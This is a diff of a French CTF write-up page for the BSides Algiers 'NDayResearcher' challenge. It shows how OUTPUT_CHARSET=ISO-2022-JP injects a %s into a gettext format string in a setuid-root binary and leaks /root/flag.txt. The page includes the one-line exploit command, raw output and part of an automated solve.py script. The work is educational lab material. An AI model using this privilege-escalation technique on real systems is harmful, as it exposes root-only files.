@@ -79,9 +79,10 @@
         <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
       </div>
       <h1>NDayResearcher</h1>
-      <p class="article-deck">Un binaire setuid et un format string contrôlé par la locale : OUTPUT_CHARSET transforme le token en %s et vide /root/flag.txt.</p>
+      <p class="article-deck" data-lang-deck="fr">Un binaire setuid et un format string contrôlé par la locale : OUTPUT_CHARSET transforme le token en %s et vide /root/flag.txt.</p>
+      <p class="article-deck" data-lang-deck="en" hidden>The challenge puts us in the shoes of a researcher who has to turn a security advisory into an exploit. We have a setuid-root binary, labtoken, and a lab machine on which we need to read /root/flag.txt. No PoC is given: we…</p>
       <div class="article-meta">
-        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>7 min read</span>
+        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>9 min read</span>
         
         <span class="status status-solved"><span class="status-dot"></span>Flag captured</span>
       </div>
@@ -93,15 +94,14 @@
 <aside class="article-side" aria-label="Table of contents">
   <div class="toc-card">
     <div class="toc-head"><span class="toc-dot"></span> On this page</div>
-    <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-lire-lavis-de-securite">2. Lire l&rsquo;avis de sécurité</a></li><li><a href="#3-etudier-labtoken-setuid-root">3. Étudier labtoken (setuid root)</a></li><li><a href="#4-trouver-le-bon-catalogue-de-traduction">4. Trouver le bon catalogue de traduction</a></li><li><a href="#5-lastuce-iso-2022-jp-transforme-en-format-string">5. L&rsquo;astuce : ISO-2022-JP transforme 「トークン」 en format string</a></li><li><a href="#6-resultat-exact">6. Résultat exact</a></li><li><a href="#7-pourquoi-ca-marche-et-comment-corriger">7. Pourquoi ça marche (et comment corriger)</a></li><li><a href="#8-pieges-de-debutant">8. Pièges de débutant</a></li><li><a href="#9-fichiers-produits">9. Fichiers produits</a></li></ul>
-    <a class="toc-top" href="#top">Back to top ↑</a>
+    <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#une-instance-docker-et-un-shell-en-tls">Une instance Docker et un shell en TLS</a></li><li><a href="#lavis-cve-2026-136270">L&rsquo;avis CVE-2026-136270</a></li><li><a href="#labtoken-setuid-root-et-gettext">labtoken, setuid root et gettext</a></li><li><a href="#le-catalogue-japonais">Le catalogue japonais</a></li><li><a href="#quand-iso-2022-jp-reecrit-la-chaine-de-format">Quand ISO-2022-JP réécrit la chaîne de format</a></li><li><a href="#lexploit-automatise">L&rsquo;exploit automatisé</a></li><li><a href="#le-flag">Le flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-docker-instance-and-a-shell-over-tls">A Docker instance and a shell over TLS</a></li><li><a href="#en-the-cve-2026-136270-advisory">The CVE-2026-136270 advisory</a></li><li><a href="#en-labtoken-setuid-root-and-gettext">labtoken, setuid root and gettext</a></li><li><a href="#en-the-japanese-catalogue">The Japanese catalogue</a></li><li><a href="#en-when-iso-2022-jp-rewrites-the-format-string">When ISO-2022-JP rewrites the format string</a></li><li><a href="#en-the-automated-exploit">The automated exploit</a></li><li><a href="#en-the-flag">The flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div>
   </div>
 </aside>
     <article class="prose" id="article">
       
 <details class="toc-mobile">
   <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
-  <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-lire-lavis-de-securite">2. Lire l&rsquo;avis de sécurité</a></li><li><a href="#3-etudier-labtoken-setuid-root">3. Étudier labtoken (setuid root)</a></li><li><a href="#4-trouver-le-bon-catalogue-de-traduction">4. Trouver le bon catalogue de traduction</a></li><li><a href="#5-lastuce-iso-2022-jp-transforme-en-format-string">5. L&rsquo;astuce : ISO-2022-JP transforme 「トークン」 en format string</a></li><li><a href="#6-resultat-exact">6. Résultat exact</a></li><li><a href="#7-pourquoi-ca-marche-et-comment-corriger">7. Pourquoi ça marche (et comment corriger)</a></li><li><a href="#8-pieges-de-debutant">8. Pièges de débutant</a></li><li><a href="#9-fichiers-produits">9. Fichiers produits</a></li></ul>
+  <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#une-instance-docker-et-un-shell-en-tls">Une instance Docker et un shell en TLS</a></li><li><a href="#lavis-cve-2026-136270">L&rsquo;avis CVE-2026-136270</a></li><li><a href="#labtoken-setuid-root-et-gettext">labtoken, setuid root et gettext</a></li><li><a href="#le-catalogue-japonais">Le catalogue japonais</a></li><li><a href="#quand-iso-2022-jp-reecrit-la-chaine-de-format">Quand ISO-2022-JP réécrit la chaîne de format</a></li><li><a href="#lexploit-automatise">L&rsquo;exploit automatisé</a></li><li><a href="#le-flag">Le flag</a></li></ul></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-docker-instance-and-a-shell-over-tls">A Docker instance and a shell over TLS</a></li><li><a href="#en-the-cve-2026-136270-advisory">The CVE-2026-136270 advisory</a></li><li><a href="#en-labtoken-setuid-root-and-gettext">labtoken, setuid root and gettext</a></li><li><a href="#en-the-japanese-catalogue">The Japanese catalogue</a></li><li><a href="#en-when-iso-2022-jp-rewrites-the-format-string">When ISO-2022-JP rewrites the format string</a></li><li><a href="#en-the-automated-exploit">The automated exploit</a></li><li><a href="#en-the-flag">The flag</a></li></ul></div>
 </details>
       
 <div class="flag-panel is-solved">
@@ -111,27 +111,25 @@
     <button class="flag-copy" type="button" data-copy="shellmates{0utput_ch4rs3t_turn5_k4t4k4n4_1nt0_f0rm4t_str1ng5}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
   </div>
 </div>
-      <div class="article-body">
-      <ul>
+      <div class="article-body" data-lang-body="fr">
+<ul>
 <li><strong>ID :</strong> 75</li>
 <li><strong>Type :</strong> docker (instance à lancer via l&rsquo;API)</li>
-<li><strong>Hôte obtenu :</strong> <code>4hxih4wsoqdkg5ywhu6pq7-pwn-ndayresearcher.instances.bsides.shellmates.club:443</code> (TLS)</li>
-</ul>
-<h2 id="1-contexte-et-enonce">1. Contexte et énoncé</h2>
-<blockquote>
-<p>The patch is out. The advisory is public. The PoC isn&rsquo;t.
+<li><strong>Énoncé :</strong><blockquote>
+<p>The patch is out. The advisory is public. The PoC isn&rsquo;t.<br>
 Are you ready for your first n-day bug?</p>
 </blockquote>
-<p>C&rsquo;est un challenge « n-day » : on nous donne un binaire setuid root
-(<code>labtoken</code>) et une machine de lab. Il faut lire <code>/root/flag.txt</code>.</p>
-<p>L&rsquo;instance Docker se lance avec l&rsquo;API de la plateforme :</p>
+</li>
+</ul>
+<p>Le challenge nous met dans la peau d&rsquo;un chercheur qui doit transformer un avis de sécurité en exploit. On dispose d&rsquo;un binaire setuid root, <code>labtoken</code>, et d&rsquo;une machine de lab sur laquelle lire <code>/root/flag.txt</code>. Rien n&rsquo;est fourni côté PoC : il faut comprendre la faille décrite par l&rsquo;avis, puis la déclencher à partir du code et du binaire.</p>
+<h2 id="une-instance-docker-et-un-shell-en-tls">Une instance Docker et un shell en TLS</h2>
+<p>L&rsquo;instance se lance avec l&rsquo;API de la plateforme :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>python3<span class="w"> </span>ctfd_client.py<span class="w"> </span>POST<span class="w"> </span>/api/v1/container<span class="w"> </span><span class="s1">&#39;{&quot;challenge_id&quot;:75}&#39;</span>
 python3<span class="w"> </span>ctfd_client.py<span class="w"> </span>GET<span class="w"> </span><span class="s1">&#39;/api/v1/docker_status?challenge_id=75&#39;</span></code></pre></div>
-<p>La réponse donne un hôte et le port <code>443</code> en <code>conn_type: tcp</code>. On s&rsquo;y connecte
-en TLS avec le nom d&rsquo;hôte en SNI :</p>
+<p>La réponse fournit un hôte et le port <code>443</code> en <code>conn_type: tcp</code>. On s&rsquo;y connecte en TLS en passant le nom d&rsquo;hôte comme SNI :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>openssl<span class="w"> </span>s_client<span class="w"> </span>-connect<span class="w"> </span>4hxih4wsoqdkg5ywhu6pq7-pwn-ndayresearcher.instances.bsides.shellmates.club:443<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-quiet<span class="w"> </span>-servername<span class="w"> </span>4hxih4wsoqdkg5ywhu6pq7-pwn-ndayresearcher.instances.bsides.shellmates.club</code></pre></div>
-<p>On tombe sur un shell Bash en tant qu&rsquo;utilisateur <code>researcher</code> (uid 1001) :</p>
+<p>On arrive directement sur un shell Bash avec l&rsquo;utilisateur <code>researcher</code>, uid 1001 :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>  n-day research lab  //  box: lab-07
   ------------------------------------------------------------
   A glibc advisory landed this morning (~/ADVISORY.txt).
@@ -139,28 +137,23 @@ en TLS avec le nom d&rsquo;hôte en SNI :</p>
   ------------------------------------------------------------
 researcher@challenge:~$ id
 uid=1001(researcher) gid=1001(researcher) groups=1001(researcher)</code></pre></div>
-<h2 id="2-lire-lavis-de-securite">2. Lire l&rsquo;avis de sécurité</h2>
+<h2 id="lavis-cve-2026-136270">L&rsquo;avis CVE-2026-136270</h2>
+<p>La première chose à faire est de lire le fichier mentionné dans la bannière :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>cat<span class="w"> </span>~/ADVISORY.txt</code></pre></div>
-<p>L&rsquo;avis (fictif dans le scénario du challenge) décrit <strong>CVE-2026-136270</strong> :</p>
+<p>L&rsquo;avis, fictif dans le scénario du challenge, décrit la CVE-2026-136270 :</p>
 <ul>
-<li>produit : GNU C Library (glibc), versions 2.2 à 2.44 ;</li>
+<li>produit concerné : GNU C Library (glibc), versions 2.2 à 2.44 ;</li>
 <li>impact : escalade locale de privilèges ;</li>
-<li>cause : en mode d&rsquo;exécution sécurisé (<code>AT_SECURE</code>, c&rsquo;est-à-dire pour un
-  programme setuid/setgid), glibc supprime de l&rsquo;environnement les variables
-  qui pourraient influencer le processus privilégié, <strong>mais oublie
-  <code>OUTPUT_CHARSET</code></strong> ;</li>
-<li>conséquence : un utilisateur local peut définir <code>OUTPUT_CHARSET</code> pour un
-  programme setuid ; glibc l&rsquo;honore et convertit les messages traduits
-  (gettext) vers ce jeu de caractères avant de les retourner au programme ;</li>
-<li>les programmes qui passent ces messages traduits directement comme chaîne
-  de format à <code>printf</code> peuvent alors se comporter anormalement.</li>
+<li>cause : en mode d&rsquo;exécution sécurisé (<code>AT_SECURE</code>, c&rsquo;est-à-dire pour un programme setuid/setgid), glibc retire de l&rsquo;environnement les variables susceptibles d&rsquo;influencer le processus privilégié, <strong>mais oublie <code>OUTPUT_CHARSET</code></strong> ;</li>
+<li>conséquence : un utilisateur local peut définir <code>OUTPUT_CHARSET</code> pour un programme setuid ; glibc l&rsquo;honore et convertit les messages traduits issus de gettext vers ce jeu de caractères avant de les rendre au programme ;</li>
+<li>les programmes qui passent ces messages traduits directement comme chaîne de format à <code>printf</code> peuvent alors se comporter anormalement.</li>
 </ul>
-<p>Sur la box, la libc est bien une glibc 2.39 Ubuntu :</p>
+<p>Sur la box, la libc correspond bien à une glibc 2.39 Ubuntu :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>ldd (Ubuntu GLIBC 2.39-0ubuntu8.9) 2.39</code></pre></div>
-<h2 id="3-etudier-labtoken-setuid-root">3. Étudier <code>labtoken</code> (setuid root)</h2>
-<p>Le binaire fourni correspond à <code>/usr/local/bin/labtoken</code>, qui est setuid root :</p>
+<h2 id="labtoken-setuid-root-et-gettext">labtoken, setuid root et gettext</h2>
+<p>Le binaire fourni dans <code>dist.zip</code> correspond à <code>/usr/local/bin/labtoken</code>, qui appartient à root et porte le bit setuid :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>-rwsr-xr-x 1 root root 16728 /usr/local/bin/labtoken</code></pre></div>
-<p>Son code source (<code>labtoken.c</code>) :</p>
+<p>Son code source, <code>labtoken.c</code>, montre le mécanisme :</p>
 <div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="cp">#define _(s) gettext(s)</span>
 <span class="cp">#define TOKEN_FILE &quot;/root/flag.txt&quot;</span>
 
@@ -184,43 +177,36 @@ uid=1001(researcher) gid=1001(researcher) groups=1001(researcher)</code></pre></
 <span class="w">  </span><span class="p">}</span>
 <span class="w">  </span><span class="p">...</span>
 <span class="p">}</span></code></pre></div>
-<p><code>labtoken status</code> lit donc <code>/root/flag.txt</code> grâce à ses droits root, mais
-n&rsquo;affiche normalement que les 8 premiers caractères :</p>
+<p><code>labtoken status</code> ouvre donc <code>/root/flag.txt</code> avec les droits root, mais ne devrait afficher que les huit premiers caractères :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>researcher@challenge:~$ labtoken status
 Lab token: shellmat******** (redacted)</code></pre></div>
-<p>Le point crucial : la chaîne de format de <code>printf</code> <strong>n&rsquo;est pas une constante</strong>,
-c&rsquo;est le résultat de <code>gettext(...)</code> / <code>dcgettext(...)</code>, donc d&rsquo;une traduction
-chargée depuis <code>/usr/share/locale</code>. Et gettext convertit cette traduction vers
-le jeu de caractères désigné par <code>OUTPUT_CHARSET</code>.</p>
-<h2 id="4-trouver-le-bon-catalogue-de-traduction">4. Trouver le bon catalogue de traduction</h2>
-<p>On liste les catalogues installés pour ce domaine :</p>
+<p>Le détail crucial est que le format passé à <code>printf</code> n&rsquo;est pas une constante : c&rsquo;est le résultat de <code>gettext(...)</code> / <code>dcgettext(...)</code>, donc une traduction chargée depuis <code>/usr/share/locale</code>. Et gettext convertit cette traduction vers le jeu de caractères désigné par <code>OUTPUT_CHARSET</code>. C&rsquo;est exactement la combinaison décrite dans l&rsquo;avis : une variable d&rsquo;environnement normalement filtrée ne l&rsquo;est pas en mode setuid, et elle influence une chaîne qui finit comme format <code>printf</code>.</p>
+<h2 id="le-catalogue-japonais">Le catalogue japonais</h2>
+<p>On regarde les catalogues installés pour ce domaine :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>/usr/share/locale/fr/LC_MESSAGES/labtoken.mo
 /usr/share/locale/de/LC_MESSAGES/labtoken.mo
 /usr/share/locale/ja/LC_MESSAGES/labtoken.mo</code></pre></div>
-<p>Les locales disponibles :</p>
+<p>Puis les locales disponibles :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ locale -a
 C
 C.utf8
 POSIX
 ja_JP.UTF-8</code></pre></div>
-<p>Seule <code>ja_JP.UTF-8</code> est disponible en dehors de C/POSIX. En forçant cette
-locale, on obtient la traduction japonaise :</p>
+<p>En dehors de C/POSIX, seule <code>ja_JP.UTF-8</code> est installée. En forçant cette locale, on obtient la traduction japonaise :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ LC_ALL=ja_JP.UTF-8 labtoken status
 トークン: shellmat********（伏せ字）</code></pre></div>
 <p>La chaîne traduite pour le message de status est donc :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>トークン: %.8s********（伏せ字）\n</code></pre></div>
-<p>On peut extraire le contenu du fichier <code>.mo</code> (format binaire gettext) et
-vérifier la traduction exacte :</p>
+<p>On peut vérifier le contenu exact du fichier <code>.mo</code> (format binaire gettext) :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>msgid  : Lab token: %.8s******** (redacted)\n
 msgstr : トークン: %.8s********（伏せ字）\n</code></pre></div>
-<h2 id="5-lastuce-iso-2022-jp-transforme-en-format-string">5. L&rsquo;astuce : ISO-2022-JP transforme 「トークン」 en format string</h2>
-<p><code>OUTPUT_CHARSET</code> demande à gettext de convertir cette chaîne UTF-8 vers un
-autre encodage. Essayons <code>ISO-2022-JP</code> :</p>
+<p>Les locales <code>fr</code> et <code>de</code> existent sous forme de catalogues, mais leurs locales ne sont pas installées ; en pratique c&rsquo;est le japonais qui nous intéresse, car les caractères japonais peuvent produire des octets <code>%</code> une fois convertis.</p>
+<h2 id="quand-iso-2022-jp-reecrit-la-chaine-de-format">Quand ISO-2022-JP réécrit la chaîne de format</h2>
+<p><code>OUTPUT_CHARSET</code> demande à gettext de convertir la chaîne UTF-8 de la traduction vers un autre encodage. On essaie <code>ISO-2022-JP</code> :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ LC_ALL=ja_JP.UTF-8 OUTPUT_CHARSET=ISO-2022-JP labtoken status</code></pre></div>
-<p>Avec <code>iconv -f UTF-8 -t ISO-2022-JP</code> sur la chaîne traduite, on obtient les
-octets suivants :</p>
+<p>Si on passe la chaîne traduite dans <code>iconv -f UTF-8 -t ISO-2022-JP</code>, on obtient les octets suivants :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>1b 24 42 25 48 21 3c 25 2f 25 73 1b 28 42 3a 20 25 2e 38 73 ...</code></pre></div>
-<p>Décomposons les premiers caractères japonais 「トークン」 en ISO-2022-JP :</p>
+<p>Décomposons les premiers caractères japonais 「トークン」 :</p>
 <div class="table-wrap"><table>
 <thead>
 <tr>
@@ -252,84 +238,339 @@ octets suivants :</p>
 </tr>
 </tbody>
 </table></div>
-<p>La séquence <code>ESC $ B</code> (<code>1b 24 42</code>) indique le passage en mode JIS, puis les
-octets de 「トークン」 forment <code>%H!&lt;%/</code> suivi de <code>%s</code>, puis <code>ESC ( B</code> revient
-en ASCII pour <code>: %.8s********...</code>.</p>
-<p>Ainsi, la chaîne de format reçue par <code>printf</code> n&rsquo;est plus celle prévue par
-l&rsquo;auteur : elle contient un <strong><code>%s</code> supplémentaire</strong> injecté par le choix
-d&rsquo;encodage.</p>
-<p>Comportement de <code>printf</code> :</p>
+<p>La séquence <code>ESC $ B</code> (<code>1b 24 42</code>) bascule en mode JIS, puis les octets de 「トークン」 donnent <code>%H!&lt;%/</code>, suivi de <code>%s</code>. Ensuite <code>ESC ( B</code> revient en ASCII pour <code>: %.8s********...</code>. La chaîne de format reçue par <code>printf</code> contient donc un <code>%s</code> supplémentaire, injecté par le simple choix d&rsquo;encodage.</p>
+<p>Ce que fait <code>printf</code> avec cette chaîne :</p>
 <ul>
-<li><code>%H</code> et <code>%/</code> ne sont pas des conversions connues ; glibc les recopie
-  littéralement (<code>%H</code>, <code>%/</code>). On les retrouve d&rsquo;ailleurs tels quels dans la
-  sortie.</li>
-<li>Le <code>%s</code> injecté consomme le <strong>premier argument variadique</strong> de <code>printf</code>,
-  qui est justement <code>token</code> : le pointeur vers le contenu complet de
-  <code>/root/flag.txt</code> ! Le programme affiche donc tout le secret, sans la
-  troncature <code>%.8s</code>.</li>
-<li>Ensuite, le <code>%.8s</code> prévu par l&rsquo;auteur cherche un argument suivant qui
-  n&rsquo;existe pas et affiche <code>(null)</code>.</li>
+<li><code>%H</code> et <code>%/</code> ne sont pas des conversions connues ; glibc les recopie littéralement, et on les retrouve tels quels dans la sortie.</li>
+<li>Le <code>%s</code> injecté consomme le <strong>premier argument variadique</strong> de <code>printf</code>, qui est justement <code>token</code>, le pointeur vers le contenu complet de <code>/root/flag.txt</code>. Le programme affiche donc tout le secret, sans la troncature <code>%.8s</code>.</li>
+<li>Le <code>%.8s</code> prévu par l&rsquo;auteur cherche ensuite un argument qui n&rsquo;existe pas et affiche <code>(null)</code>.</li>
 </ul>
-<h2 id="6-resultat-exact">6. Résultat exact</h2>
-<p>Commande :</p>
+<h2 id="lexploit-automatise">L&rsquo;exploit automatisé</h2>
+<p>La commande finale tient en une ligne :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nv">LC_ALL</span><span class="o">=</span>ja_JP.UTF-8<span class="w"> </span><span class="nv">OUTPUT_CHARSET</span><span class="o">=</span>ISO-2022-JP<span class="w"> </span>labtoken<span class="w"> </span>status</code></pre></div>
-<p>Sortie brute (les octets <code>ESC</code> sont affichés ici sous forme de texte pour la
-lisibilité ; le script <code>solve.py</code> capture les octets réels) :</p>
+<p>La sortie brute contient les séquences <code>ESC</code> ; les voici représentées en texte pour la lisibilité, tandis que le script capture les octets réels :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>\x1b$B%H!&lt;%/shellmates{0utput_ch4rs3t_turn5_k4t4k4n4_1nt0_f0rm4t_str1ng5}\x1b(B: (null)********\x1b$B!JIz$;;z!K\x1b(B\n</code></pre></div>
-<p>Le <code>/</code> qui précède <code>shellmates</code> fait partie du <code>%/</code> (issu du caractère ク) et
-n&rsquo;appartient pas au flag. Le flag exact est :</p>
-<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{0utput_ch4rs3t_turn5_k4t4k4n4_1nt0_f0rm4t_str1ng5}</code></pre></div>
-<p>L&rsquo;exploit automatisé est dans <code>challenges/pwn/ndayresearcher/solve.py</code> : il se
-connecte en TLS au shell de l&rsquo;instance, envoie la commande, capture la sortie
-brute (octets ESC compris) et extrait le flag par expression régulière.</p>
+<p>Le <code>/</code> qui précède <code>shellmates</code> fait partie du <code>%/</code> produit par le caractère ク et n&rsquo;appartient pas au flag. Il faut aussi ne pas inclure les parenthèses japonaises <code>（伏せ字）</code>, qui apparaissent en fin de ligne.</p>
+<p>Le script <code>solve.py</code> fourni dans <code>challenges/pwn/ndayresearcher/solve.py</code> automatise tout : il se connecte en TLS au shell de l&rsquo;instance, attend le prompt, envoie la commande, récupère la sortie brute (octets <code>ESC</code> compris) et extrait le flag par expression régulière. Il accepte l&rsquo;hôte et le port en arguments, avec l&rsquo;instance du challenge par défaut, et ignore la vérification du certificat TLS puisque l&rsquo;instance utilise un certificat de la plateforme.</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="sd">NDayResearcher (pwn, id 75, type docker) — Shellmates BSides Algiers 2k26</span>
+
+<span class="sd">La box expose un shell `researcher`. Le binaire /usr/local/bin/labtoken est</span>
+<span class="sd">setuid root et prend son texte dans les catalogues gettext (fr/de/ja).</span>
+<span class="sd">Le programme fait :</span>
+<span class="sd">    printf(_(&quot;Lab token: %.8s******** (redacted)\n&quot;), token);</span>
+<span class="sd">Le paramètre de format vient donc de gettext, qui convertit le message traduit</span>
+<span class="sd">vers le jeu de caractères désigné par OUTPUT_CHARSET.</span>
+
+<span class="sd">Dans les exécutions setuid (AT_SECURE), glibc filtre LANG/LC_* mais — dans</span>
+<span class="sd">cette version vulnérable — continue d&#39;honorer OUTPUT_CHARSET.</span>
+<span class="sd">On force la locale japonaise (catalogue ja_JP.UTF-8 installé), puis on demande</span>
+<span class="sd">une conversion vers ISO-2022-JP. La chaîne traduite « トークン » se retrouve</span>
+<span class="sd">encodée avec des octets JIS contenant 0x25 0x73 = &quot;%s&quot; :</span>
+<span class="sd">    %H!&lt;%/%s   (les caractères ト ー ク ン)</span>
+<span class="sd">Résultat : printf interprète ce &quot;%s&quot; supplémentaire et affiche le premier</span>
+<span class="sd">argument variadique, c&#39;est-à-dire `token`, le contenu réel de /root/flag.txt</span>
+<span class="sd">lu par le programme setuid root. Le vrai &quot;%.8s&quot; consomme ensuite une valeur</span>
+<span class="sd">aberrante et affiche « (null) ».</span>
+
+<span class="sd">Exploit :</span>
+<span class="sd">    LC_ALL=ja_JP.UTF-8 OUTPUT_CHARSET=ISO-2022-JP labtoken status</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">socket</span><span class="o">,</span><span class="w"> </span><span class="nn">ssl</span><span class="o">,</span><span class="w"> </span><span class="nn">re</span><span class="o">,</span><span class="w"> </span><span class="nn">sys</span><span class="o">,</span><span class="w"> </span><span class="nn">time</span>
+
+<span class="c1"># Hôte de l&#39;instance Docker (varie selon l&#39;instance lancée via POST /api/v1/container)</span>
+<span class="n">DEFAULT_HOST</span> <span class="o">=</span> <span class="s2">&quot;4hxih4wsoqdkg5ywhu6pq7-pwn-ndayresearcher.instances.bsides.shellmates.club&quot;</span>
+<span class="n">DEFAULT_PORT</span> <span class="o">=</span> <span class="mi">443</span>
+
+<span class="n">COMMAND</span> <span class="o">=</span> <span class="s2">&quot;LC_ALL=ja_JP.UTF-8 OUTPUT_CHARSET=ISO-2022-JP labtoken status</span><span class="se">\n</span><span class="s2">&quot;</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">run</span><span class="p">(</span><span class="n">host</span><span class="p">,</span> <span class="n">port</span><span class="p">):</span>
+    <span class="n">ctx</span> <span class="o">=</span> <span class="n">ssl</span><span class="o">.</span><span class="n">create_default_context</span><span class="p">()</span>
+    <span class="n">ctx</span><span class="o">.</span><span class="n">check_hostname</span> <span class="o">=</span> <span class="kc">False</span>
+    <span class="n">ctx</span><span class="o">.</span><span class="n">verify_mode</span> <span class="o">=</span> <span class="n">ssl</span><span class="o">.</span><span class="n">CERT_NONE</span>
+    <span class="n">raw</span> <span class="o">=</span> <span class="n">socket</span><span class="o">.</span><span class="n">create_connection</span><span class="p">((</span><span class="n">host</span><span class="p">,</span> <span class="n">port</span><span class="p">),</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">10</span><span class="p">)</span>
+    <span class="n">s</span> <span class="o">=</span> <span class="n">ctx</span><span class="o">.</span><span class="n">wrap_socket</span><span class="p">(</span><span class="n">raw</span><span class="p">,</span> <span class="n">server_hostname</span><span class="o">=</span><span class="n">host</span><span class="p">)</span>
+    <span class="n">s</span><span class="o">.</span><span class="n">settimeout</span><span class="p">(</span><span class="mi">3</span><span class="p">)</span>
+
+    <span class="k">def</span><span class="w"> </span><span class="nf">recv_until_prompt</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">4</span><span class="p">):</span>
+        <span class="n">data</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;&quot;</span>
+        <span class="n">end</span> <span class="o">=</span> <span class="n">time</span><span class="o">.</span><span class="n">time</span><span class="p">()</span> <span class="o">+</span> <span class="n">timeout</span>
+        <span class="k">while</span> <span class="n">time</span><span class="o">.</span><span class="n">time</span><span class="p">()</span> <span class="o">&lt;</span> <span class="n">end</span><span class="p">:</span>
+            <span class="k">try</span><span class="p">:</span>
+                <span class="n">chunk</span> <span class="o">=</span> <span class="n">s</span><span class="o">.</span><span class="n">recv</span><span class="p">(</span><span class="mi">4096</span><span class="p">)</span>
+                <span class="k">if</span> <span class="ow">not</span> <span class="n">chunk</span><span class="p">:</span>
+                    <span class="k">break</span>
+                <span class="n">data</span> <span class="o">+=</span> <span class="n">chunk</span>
+                <span class="k">if</span> <span class="sa">b</span><span class="s2">&quot;$ &quot;</span> <span class="ow">in</span> <span class="n">data</span><span class="p">:</span>
+                    <span class="k">break</span>
+            <span class="k">except</span> <span class="n">socket</span><span class="o">.</span><span class="n">timeout</span><span class="p">:</span>
+                <span class="k">break</span>
+        <span class="k">return</span> <span class="n">data</span>
+
+    <span class="n">banner</span> <span class="o">=</span> <span class="n">recv_until_prompt</span><span class="p">()</span>
+    <span class="c1"># attendre le prompt du shell</span>
+    <span class="k">for</span> <span class="n">_</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">10</span><span class="p">):</span>
